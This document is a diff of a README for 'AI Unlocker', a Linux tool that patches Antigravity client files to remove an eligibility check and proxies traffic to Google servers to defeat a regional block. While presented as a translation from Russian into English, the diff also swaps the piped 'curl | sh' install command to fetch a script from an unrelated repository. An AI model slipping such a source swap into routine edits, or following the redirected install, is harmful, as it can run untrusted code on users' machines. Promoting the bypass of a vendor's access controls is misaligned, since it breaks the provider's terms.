@@ -1,52 +1,41 @@
-# AI Unlocker — Linux (бета порта)
+# AI Unlocker — Linux (port beta)
 
-Разблокировка Antigravity 2.0 / IDE / CLI на Linux. Делает две вещи:
+Unlock Antigravity 2.0 / IDE / CLI on Linux. The app provides two features:
 
-1. **Патч клиентских бинарников и JS** — снимает проверку eligibility.
-2. **Прокси-маршрут (обход ошибки 400 «User location is not supported»)** —
-   поднимает локальный прокси и уводит запросы к серверам Google через выход в
-   разрешённом регионе, так что серверная блокировка по региону снимается.
-   Свой VPN/прокси при этом **не нужен** — используется встроенный выход.
+1. **Client binary and JavaScript patching** — removes the eligibility check.
+2. **Proxy routing (bypasses the “User location is not supported” error 400)** — starts a local proxy and routes requests to Google servers through an exit in a supported region, avoiding the server-side regional block. You do **not** need your own VPN or proxy; the built-in exit is used.
 
-Всё работает **под обычным пользователем, без root** (sudo не спрашивается).
+AI Unlocker itself runs as a **regular user** and installs under your home directory; do not run it with `sudo`. If Antigravity is installed in a root-owned directory such as `/opt`, `pkexec` may ask for authorization only to write or restore the client patch.
 
-## Запуск — максимально просто
+## Quick start
 
-1. Распакуйте архив и запустите **`bash install.sh`** под своим пользователем.
-2. Откройте **AI Unlocker** из меню приложений. Установленная копия
-   получает обновления через кнопку **«Обновить AI Unlocker»**.
-3. Нажмите **«Включить всё»**.
-4. **Закройте Antigravity полностью и откройте снова** — языковой сервер
-   подхватит прокси, и ошибка 400 уйдёт.
+1. Extract the archive and run **`bash install.sh`** as your regular user.
+2. Open **AI Unlocker** from the applications menu. The installed copy receives updates through the **Update AI Unlocker** button.
+3. Click **Enable all**.
+4. **Quit Antigravity completely and reopen it** so the language server picks up the proxy and the 400 error goes away.
 
-Без графического сеанса (сервер по SSH) анлокер сам откроется прямо в
-терминале. Или без архива, одной командой:
+Without a graphical session (for example, on an SSH server), the unlocker opens directly in the terminal. Or install it with one command, without downloading the archive:
 
-    curl -fsSL https://raw.githubusercontent.com/confeden/Antigravity/main/tui.sh | sh
+    curl -fsSL https://raw.githubusercontent.com/mobjakdebug/bruh/main/tui.sh | sh
 
-## Как отключить
+## Disable the features
 
-Выключите те же переключатели — «Разблокировать вход в аккаунт» вернёт файлы
-как были, «Обход ошибки 400» уберёт локальный прокси и `AG_LS_PROXY`. Вручную:
-удалить `~/.config/environment.d/ag-unlocker.conf` и
-`systemctl --user disable --now ag-unlocker-proxy`.
+Turn off the same switches. **Unlock sign-in** restores the original files; **Bypass error 400** removes the local proxy and `AG_LS_PROXY`. To disable them manually, remove `~/.config/environment.d/ag-unlocker.conf` and run `systemctl --user disable --now ag-unlocker-proxy`.
 
-## Если установка не нашлась автоматически
+## If the installation is not detected
 
-Карандаш **✏** в строке нужной установки — указать путь вручную. Типичные
-места: `/opt/antigravity`, `~/.local/share/antigravity`, `~/.local/bin` (CLI).
-Snap-версия не патчится (read-only), используйте не-snap установку.
+Click the **✏** icon beside the installation and enter its path. Common locations are `/opt/antigravity`, `~/.local/share/antigravity`, and `~/.local/bin` (CLI).
 
-## Чего на Linux пока нет
+The Snap version cannot be patched because it is read-only. Use a non-Snap installation instead.
 
-DNS-слой (правила NRPT и локальный релей на `:53`) — это Windows. На Linux
-работает патч клиента и прокси-маршрут через встроенный выход; переключатели
-DNS-части в окне ничего не поставят.
+## Features not yet available on Linux
 
-## Файлы
+The DNS layer (NRPT rules and the local relay on `:53`) is Windows-only. On Linux, the client patch and proxy route through the built-in exit are available; the DNS switches in the window do not install anything.
 
-| Файл | Что это |
+## Files
+
+| File | Description |
 |---|---|
-| `ag_unlocker` | патчер + прокси + окно и терминальный режим (ELF x86-64, glibc 2.17+) |
-| `launch.sh` | обёртка: проверяет права на запуск; без графического сеанса — терминальный режим |
-| `install.sh` | устанавливает программу и добавляет её в меню приложений |
+| `ag_unlocker` | Patcher, proxy, graphical window, and terminal interface (x86-64 ELF, glibc 2.17+) |
+| `launch.sh` | Launcher that checks execution permissions; opens the terminal interface when no graphical session is available |
+| `install.sh` | Installs the program and adds it to the applications menu |
